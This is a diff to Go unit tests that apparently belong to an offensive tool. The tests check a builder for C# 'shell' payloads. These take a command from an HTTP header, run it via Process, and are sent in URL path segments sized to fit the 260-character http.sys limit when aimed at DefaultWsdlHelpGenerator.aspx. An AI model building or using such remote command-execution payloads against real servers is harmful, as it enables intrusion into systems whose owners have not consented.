@@ -538,12 +538,29 @@ func TestNemesCSharpSegmentCanonical(t *testing.T) {
 
 func TestNemesCSharpShellSegmentHasHeaderName(t *testing.T) {
 	seg := nemesBuildCSharpSegment("shell", "", "n", "X-abc")
-	// Must reference Request.Headers["X-abc"] so the client's cmd header name is honoured.
 	if !strings.Contains(seg, "Request.Headers%5B%2522X-abc%2522%5D") {
 		t.Errorf("csharp shell segment missing header name: %s", seg)
 	}
 	if !strings.HasPrefix(seg, ":CSCMD") {
 		t.Errorf("csharp shell prefix should be :CSCMD: %s", seg[:20])
+	}
+	// DefaultWsdlHelpGenerator.aspx imports System.Diagnostics; the payload must
+	// NOT fully-qualify Process/ProcessStartInfo (adds 36 chars and blows the
+	// 260-char segment budget — this check regresses v1.91's accidental overflow).
+	if strings.Contains(seg, "System.Diagnostics.") {
+		t.Errorf("csharp shell must drop System.Diagnostics. prefix (over-budget): %s", seg)
+	}
+	// Realistic path with an 8-char nonce, 8 dots, 6-component page: the final
+	// URL path's SEGMENT must still fit the 260-char http.sys budget. Verify
+	// end-to-end (segment check runs inside nemesBuildCSharpPath).
+	o := nemesOptions{technique: "csharp", basePath: "/", dots: 8, maxSegment: 260}
+	// m is unused for csharp dispatch, but required by nemesBuildPath signature.
+	m := nemesCanonicalMarks()
+	seg = nemesBuildCSharpSegment("shell", "", randAlnum(8), "X-"+randAlnum(3))
+	if _, err := nemesBuildPath(o,
+		"Windows/Microsoft.NET/Framework64/v4.0.30319/Config/DefaultWsdlHelpGenerator.aspx",
+		seg, "", "plain", m); err != nil {
+		t.Errorf("csharp shell payload should fit 260-char budget: %v", err)
 	}
 }
 
